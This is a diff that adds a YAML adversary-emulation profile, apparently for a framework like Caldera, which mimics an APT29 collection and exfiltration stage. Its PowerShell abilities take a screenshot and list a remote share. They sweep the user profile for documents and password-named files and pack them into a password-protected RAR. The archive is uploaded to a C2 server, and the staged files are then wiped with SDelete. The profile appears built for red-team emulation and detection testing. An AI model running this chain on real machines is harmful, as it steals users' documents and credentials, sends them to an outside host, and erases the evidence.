@@ -1,0 +1,79 @@
+id: e550f8d7-a1a2-41f4-8680-47142af1d769
+name: APT29 S1 Step 3 - VM2 Agent
+description: ---
+objective: 495a9828-cab1-44dd-a0ca-66e58177d8cc
+atomic_ordering:
+- 265e29a5-a14d-4e17-b484-fe1d5d30d0eb
+- d5170a60-3bdc-44e0-9870-a38db5c0cf81
+- c6ad7488-69a4-4155-96ca-5f728d82bdab
+- 49af4d9b-f104-470d-887b-a53385527fc9
+- daf90351-8294-42ed-87d6-4ea7a9f49f1f
+abilities:
+ 265e29a5-a14d-4e17-b484-fe1d5d30d0eb:
+  name:  Screen Capture Lab (T1113)
+  tactic:  collection
+  technique_name:  "Screen Capture"
+  technique_id:  T1113
+  executors: 
+   - psh:
+     platform: windows
+     command: |
+       Import-Module .\Get-Screenshot.ps1 -Verbose -Force -ErrorAction Stop; $shot = Get-Screenshot; if (-not $shot) { throw 'No screenshot data returned' }; Write-Output ("Screenshot captured; base64 characters: " + $shot.Length);
+ d5170a60-3bdc-44e0-9870-a38db5c0cf81:
+  name:  File and Directory Discovery (T1083)
+  tactic:  discovery
+  technique_name:  "File and Directory Discovery"
+  technique_id:  T1083
+  executors: 
+   - psh:
+     platform: windows
+     command: |
+       ls #{remote.file.share}
+   - pwsh:
+     platform: windows
+     command: |
+       ls #{remote.file.share}
+ c6ad7488-69a4-4155-96ca-5f728d82bdab:
+  name:  Automated document collection Lab (T1119)
+  tactic:  execution
+  technique_name:  "Command and Scripting Interpreter: PowerShell"
+  technique_id:  T1059.001
+  executors: 
+   - psh:
+     platform: windows
+     command: |
+       $rar = 'C:\Windows\Temp\Rar.exe';
+       if (Test-Path -LiteralPath '.\Rar.exe' -PathType Leaf) { Move-Item -LiteralPath '.\Rar.exe' -Destination $rar -Force };
+       if (-not (Test-Path -LiteralPath $rar -PathType Leaf)) { throw 'Rar.exe is missing' };
+       
+       $extensions = @('.doc','.xps','.xls','.ppt','.pps','.wps','.wpd','.ods','.odt','.lwp','.jtd','.pdf','.zip','.rar','.docx','.url','.xlsx','.pptx','.ppsx','.pst','.ost','.jpg','.txt','.lnk');
+       $files = @(Get-ChildItem -LiteralPath $env:USERPROFILE -Recurse -File -ErrorAction SilentlyContinue | Where-Object { ($extensions -contains $_.Extension.ToLowerInvariant()) -or ($_.Name -match '(?i)psw|pass|login|admin|sifr|sifer') -or ($_.Name -match '(?i)vpn$') } | Select-Object -ExpandProperty FullName);
+       if ($files.Count -eq 0) { throw "No matching files found under $env:USERPROFILE" };
+       Write-Output "Found $($files.Count) matching file(s)";
+       
+       $workingZip = Join-Path $env:APPDATA 'working.zip';
+       Compress-Archive -LiteralPath $files -CompressionLevel Optimal -DestinationPath $workingZip -Force -ErrorAction Stop;
+       $finalZip = Join-Path $env:USERPROFILE 'Desktop\working.zip';
+       & $rar a -hpfGzq5yKw $finalZip $workingZip;
+       if ($LASTEXITCODE -ne 0) { throw "RAR failed with exit code $LASTEXITCODE" };
+       Get-Item -LiteralPath $finalZip | Select-Object FullName,Length;
+ 49af4d9b-f104-470d-887b-a53385527fc9:
+  name:  Data from staged file and Exfiltration over C2 Channel Lab Part 2
+  tactic:  exfiltration
+  technique_name:  "Exfiltration Over C2 Channel"
+  technique_id:  T1041
+  executors: 
+   - psh:
+     platform: windows
+     command: |
+       $ErrorActionPreference='Stop';$archive=Join-Path $env:USERPROFILE 'Desktop\working.zip';if (-not (Test-Path -LiteralPath $archive -PathType Leaf)) { throw "Archive missing: $archive" };Import-Module .\upload.ps1 -Verbose -Force -ErrorAction Stop;$uri='#{server}/file/upload'.Replace('\:',':');Invoke-MultipartFormDataUpload -InFile $archive -Uri $uri -AgentPaw '#{paw}' -ErrorAction Stop;Write-Output 'Upload completed';
+ daf90351-8294-42ed-87d6-4ea7a9f49f1f:
+  name:  Artifact Cleanup - Delete Staged Files Lab
+  tactic:  defense-evasion
+  technique_name:  "Indicator Removal on Host: File Deletion"
+  technique_id:  T1070.004
+  executors: 
+   - psh:
+     platform: windows
+     command: |
+       $ErrorActionPreference='Stop';$tool=Join-Path $env:PUBLIC 'APT29Lab\sdelete64.exe';if (-not (Test-Path -LiteralPath $tool -PathType Leaf)) { throw "SDelete is missing: $tool" };$targets=@((Join-Path $env:WINDIR 'Temp\Rar.exe'),(Join-Path $env:APPDATA 'working.zip'),(Join-Path $env:USERPROFILE 'Desktop\working.zip'));foreach ($target in $targets) { if (Test-Path -LiteralPath $target -PathType Leaf) { & $tool -accepteula $target;if ($LASTEXITCODE -ne 0) { throw "SDelete failed for $target with exit code $LASTEXITCODE" };Write-Output "Removed: $target" } else { Write-Output "Already absent: $target" } };
